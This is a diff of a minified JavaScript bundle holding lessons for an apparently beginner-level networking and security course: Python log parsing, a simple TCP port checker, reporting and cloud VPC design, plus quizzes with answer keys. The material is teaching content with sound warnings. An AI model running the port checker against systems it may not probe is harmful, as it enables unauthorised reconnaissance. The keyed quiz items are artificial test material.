+`,checks:[{after:"vars",q:'What does print(f"Port {p}") print if p = 22?',a:["Port 22","Port {p}",'f"Port 22"'],c:0,why:"In an f-string {p} is replaced by the variable's value."},{after:"loops",q:"How does Python know which lines belong to the loop?",a:["By their indentation","By curly braces","By a semicolon"],c:0,why:"Indented lines after the colon form the block."},{after:"func",q:"What does return do in a function?",a:["Hands a result back to the caller","Prints text on the screen","Restarts the function"],c:0,why:"print shows something; return delivers a value to keep working with."}],quiz:[{q:'What type is ["a", "b", "c"]?',a:["List","Dictionary","String","Number"],c:0,why:"Square brackets make a list."},{q:'What does "10.0.0.5".split(".") return?',a:['["10", "0", "0", "5"]',"10005",'"10 0 0 5"',"An error"],c:0,why:"split cuts text at the separator into a list."},{q:'What is len(["ok", "fail", "fail"])?',a:["3","2",'"fail"',"0"],c:0,why:"len counts the items."},{q:"What happens with for x in range(3): print(x)?",a:["It prints 0, 1, 2","It prints 1, 2, 3","It prints 3","Endless loop"],c:0,why:"range(3) counts from 0 to 2."}]},{id:"python-net",level:"automation",icon:"🔎",color:"#7ee787",minutes:16,title:"Python projects: logs, ports, reports",summary:"Three small security tools: a log analyser, a port checker for your lab and a report.",body:`
+<h2 id="logs">Project 1: find attackers in the log</h2>
+<p>In the lesson "Searching logs with grep" you counted failed SSH logins with grep. With Python you get a table per IP address – the basis of tools like <em>fail2ban</em>, which blocks attackers automatically.</p>
+<div data-widget="python" data-task="logparse"></div>
+${r({win:"<p>On Windows login attempts are not in a text file but in the Event Viewer (Security log, event ID 4625). So practise in your Ubuntu VM with <code>/var/log/auth.log</code>.</p>",mac:"<p>macOS writes logs in its own format (<code>log show</code>). Practise in your Ubuntu VM with <code>/var/log/auth.log</code>.</p>",linux:'<p>Read the real log: <code>LOG = open("/var/log/auth.log").read()</code> – that needs <code>sudo python3 script.py</code>, because only root may read the log.</p>'})}
+
+<h2 id="ports">Project 2: port checker</h2>
+<p>A port scanner tries whether it can open a TCP connection to a port (see "TCP &amp; UDP"). In the browser Python may not open real connections, so there is a simulated lab VM here:</p>
+<div data-widget="python" data-task="ports"></div>
+<p>On your computer the real <code>check_port</code> function looks like this:</p>
+<pre class="code">import socket
+
+def check_port(host, port):
+    s = socket.socket()
+    s.settimeout(0.5)
+    ok = s.connect_ex((host, port)) == 0   <span class="c"># 0 = connection works</span>
+    s.close()
+    return ok</pre>
+${o(`Only scan devices you own – your VM, your own router. Scanning other people's networks can be illegal and is often treated as an attack. See "Hacking legally: your own lab".`)}
+
+<h2 id="report">Project 3: a report</h2>
+<p>Tools are only as good as their output. <code>collections.Counter</code> counts for you and knows the most frequent entries via <code>most_common()</code>:</p>
+<div data-widget="python" data-task="report"></div>
+${s('Next you could write the report to a file (<code>open("report.txt", "w").write(...)</code>) and run the script every morning with <code>cron</code>.')}
+
+<h2 id="next">On your own computer</h2>
+${a("python-local",["Installed Python locally and ran <code>python3 --version</code>","Saved the log analyser as <code>logscan.py</code> and ran it in the VM on the real auth.log","Ran the port checker against your own VM","Extended one of the projects (e.g. report to a file, ports as argument)"])}
+
+${e("Going further with libraries",`
+<p>Python's strength is its libraries: <strong>requests</strong> for HTTP requests (e.g. your own tests against the Juice Shop), <strong>scapy</strong> for building and reading your own packets, <strong>ipaddress</strong> (built in) for subnet maths. Install with <code>pip install requests</code> – ideally in a virtual environment: <code>python3 -m venv .venv</code>.</p>`)}
+`,checks:[{after:"logs",q:"What does fails[ip] = fails.get(ip, 0) + 1 do?",a:["Counts the IP up by one, even if it is new","Deletes the IP","Resets the counter to 1"],c:0,why:"get returns 0 if the IP is not in the dictionary yet."},{after:"ports",q:"Whom may you scan with your port checker?",a:["Only your own devices or with permission","Any public IP","The school website"],c:0,why:"Scanning other people's systems can be illegal."},{after:"report",q:'What does Counter(["a","b","a"]).most_common(1) return?',a:['[("a", 2)]','["a"]',"2"],c:0,why:"most_common(n) returns the n most frequent (value, count) pairs."}],quiz:[{q:"What does connect_ex(...) == 0 mean in the port check?",a:["The TCP connection worked – the port is open","The port is closed","The host does not exist","A timeout"],c:0,why:"connect_ex returns 0 on success, otherwise an error code."},{q:"Why does reading /var/log/auth.log need sudo?",a:["Only root may read the log","Python always needs sudo","The file is encrypted","It does not need sudo"],c:0,why:"Logs with login data are protected for good reason."},{q:"What is python3 -m venv .venv for?",a:["Creating a separate environment for a project's packages","Starting a VPN","Uninstalling Python","Encrypting the code"],c:0,why:"That way packages of different projects do not get in each other's way."},{q:"Which tool blocks attackers automatically based on logs?",a:["fail2ban","Wireshark","Burp","grep"],c:0,why:"fail2ban reads logs and blocks IPs with too many failures via the firewall."}]}],l=[{id:"what-is-a-network",level:"foundations",icon:"🕸️",color:"#5cf2c2",minutes:8,title:"What is a network?",summary:"Nodes, links, topologies — and why the Internet is a network of networks.",body:`
 <h2 id="nodes-links">Nodes and links</h2>
 <p>A <strong>network</strong> is just a set of devices (<strong>nodes</strong>) connected by <strong>links</strong> so they can exchange data. Your phone, a laptop, a smart bulb, a server in a data center and the router on your shelf are all nodes. Links can be copper cables, glass fibre, or radio waves (Wi‑Fi, 5G).</p>
 ${t("Think of a road system. Houses are nodes, roads are links, and the letters and parcels moving between houses are the <em>data</em>. Networking is everything that makes sure each parcel reaches the right door — even if a road is closed.")}
@@ -838,4 +1343,4 @@ ${o("The classic cloud breach is not clever hacking: it’s a security group all
 
 ${e("Planning address ranges",`
 <p>Pick VPC ranges that don’t overlap with your office or with other VPCs you might ever connect: overlapping ranges can’t be routed to each other. Leave room: a /16 per VPC split into /20 or /24 subnets is common. The cloud reserves a few addresses in every subnet (AWS: the first four and the last).</p>`)}
-`,checks:[{after:"vpc",q:"What is a VPC?",a:["Your own isolated private network in the cloud","A virtual server","A cloud firewall rule"],c:0,why:"You pick its address range and build everything inside it."},{after:"subnets",q:"Where do databases typically go?",a:["Public subnet","Private subnet with NAT","Isolated subnet with only the local route"],c:2,why:"Databases need no Internet at all; only the app servers talk to them."},{after:"gateways",q:"Which gateway gives two-way Internet access to instances with a public IP?",a:["NAT gateway","Internet gateway","Transit gateway"],c:1,why:"The NAT gateway only allows outbound; the internet gateway works both ways."},{after:"sg",q:"What is the classic cloud security mistake?",a:["A security group open to 0.0.0.0/0 on SSH or a database port","Too many subnets","Using a NAT gateway"],c:0,why:"Allow only what’s needed, ideally by referencing other security groups."}],quiz:[{q:"What makes a subnet “public” in a VPC?",a:["Its name","A route 0.0.0.0/0 to an internet gateway","A /24 prefix","Running a web server"],c:1,why:"Public means the subnet’s route table sends Internet traffic to the internet gateway."},{q:"App servers in a private subnet need to download updates, but must not be reachable from the Internet. What do they need?",a:["An internet gateway route","A NAT gateway route","A public IP each","A bigger subnet"],c:1,why:"A NAT gateway allows outbound connections while blocking unsolicited inbound ones."},{q:"How do security groups handle reply traffic?",a:["You must allow replies explicitly","They are stateful: replies are allowed automatically","Replies always go through NAT","They block all replies"],c:1,why:"Security groups track connections, so return traffic of an allowed connection is permitted."},{q:"Why should two VPCs you want to connect not both use 10.0.0.0/16?",a:["It costs more","Overlapping ranges can’t be routed between them","AWS forbids it","DNS breaks"],c:1,why:"A router can’t tell which side 10.0.1.5 is on if both networks use the same range."}]}];export{n as MODULES_EN};
+`,checks:[{after:"vpc",q:"What is a VPC?",a:["Your own isolated private network in the cloud","A virtual server","A cloud firewall rule"],c:0,why:"You pick its address range and build everything inside it."},{after:"subnets",q:"Where do databases typically go?",a:["Public subnet","Private subnet with NAT","Isolated subnet with only the local route"],c:2,why:"Databases need no Internet at all; only the app servers talk to them."},{after:"gateways",q:"Which gateway gives two-way Internet access to instances with a public IP?",a:["NAT gateway","Internet gateway","Transit gateway"],c:1,why:"The NAT gateway only allows outbound; the internet gateway works both ways."},{after:"sg",q:"What is the classic cloud security mistake?",a:["A security group open to 0.0.0.0/0 on SSH or a database port","Too many subnets","Using a NAT gateway"],c:0,why:"Allow only what’s needed, ideally by referencing other security groups."}],quiz:[{q:"What makes a subnet “public” in a VPC?",a:["Its name","A route 0.0.0.0/0 to an internet gateway","A /24 prefix","Running a web server"],c:1,why:"Public means the subnet’s route table sends Internet traffic to the internet gateway."},{q:"App servers in a private subnet need to download updates, but must not be reachable from the Internet. What do they need?",a:["An internet gateway route","A NAT gateway route","A public IP each","A bigger subnet"],c:1,why:"A NAT gateway allows outbound connections while blocking unsolicited inbound ones."},{q:"How do security groups handle reply traffic?",a:["You must allow replies explicitly","They are stateful: replies are allowed automatically","Replies always go through NAT","They block all replies"],c:1,why:"Security groups track connections, so return traffic of an allowed connection is permitted."},{q:"Why should two VPCs you want to connect not both use 10.0.0.0/16?",a:["It costs more","Overlapping ranges can’t be routed between them","AWS forbids it","DNS breaks"],c:1,why:"A router can’t tell which side 10.0.1.5 is on if both networks use the same range."}]},...n,...i,...d];export{l as MODULES_EN};
